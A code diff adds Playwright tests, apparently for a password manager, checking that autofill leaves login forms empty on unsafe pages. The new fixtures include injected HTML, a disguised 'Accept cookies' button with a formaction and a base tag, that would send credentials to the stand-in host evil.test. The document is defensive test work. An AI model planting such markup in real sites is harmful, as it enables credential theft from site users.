@@ -46,6 +46,17 @@ async function expectEmpty(page: Page) {
   await expect(page.locator("#pass")).toHaveValue("");
 }
 
+/** Opens each page in turn, and gives it all the time it has: none is filled. */
+async function expectNoneFilled(page: Page, pages: readonly (readonly [why: string, url: string])[]) {
+  for (const [why, url] of pages) {
+    await test.step(`not: ${why}`, async () => {
+      await page.goto(url);
+      await page.waitForTimeout(NOT_FILLED_AFTER);
+      await expectEmpty(page);
+    });
+  }
+}
+
 test("fills a page as it loads once it's turned on, never with it off or the vault locked", async ({
   context,
   siteUrl,
@@ -154,20 +165,33 @@ test.describe("on a site with a login", () => {
       await serve(context, site, pages);
     await turnOn(context);
     const page = await context.newPage();
-    for (const [why, url] of [
+    await expectNoneFilled(page, [
       ["plain http, which anyone on the network can write", "http://www.shop.test/login"],
       ["a login saved for a related domain only", "https://home.shop.test/login"],
       ["two logins", "https://two.test/login"],
       ["a sandboxed page, which isn't its host's", "https://www.shop.test/sandboxed"],
       ["a form sent unencrypted", "https://www.shop.test/downgraded"],
       ["a form sent to another site", "https://www.shop.test/elsewhere"],
-    ] as const) {
-      await test.step(`not: ${why}`, async () => {
-        await page.goto(url);
-        await page.waitForTimeout(NOT_FILLED_AFTER);
-        await expectEmpty(page);
-      });
-    }
+    ]);
+    expect(passwordReads()).toBe(0);
+    await page.goto("https://www.shop.test/login");
+    await expectFilled(page);
+  });
+
+  // someone who gets HTML into the site's own page, but no script
+  test("fills no form that HTML put into the page could send elsewhere", async ({ context, passwordReads }) => {
+    const FORM = `<form id="in" method="post" action="/login">`;
+    await serve(context, "https://www.shop.test", {
+      "/login": { form: FORM },
+      "/button": { form: `<button form="in" formaction="https://evil.test">Accept cookies</button>${FORM}` },
+      "/base": { form: `<base href="https://evil.test"><form method="post" action="&nbsp;">` },
+    });
+    await turnOn(context);
+    const page = await context.newPage();
+    await expectNoneFilled(page, [
+      ["a button elsewhere on the page sends it to another site", "https://www.shop.test/button"],
+      ["its address only looks empty, and the page's base is another site", "https://www.shop.test/base"],
+    ]);
     expect(passwordReads()).toBe(0);
     await page.goto("https://www.shop.test/login");
     await expectFilled(page);
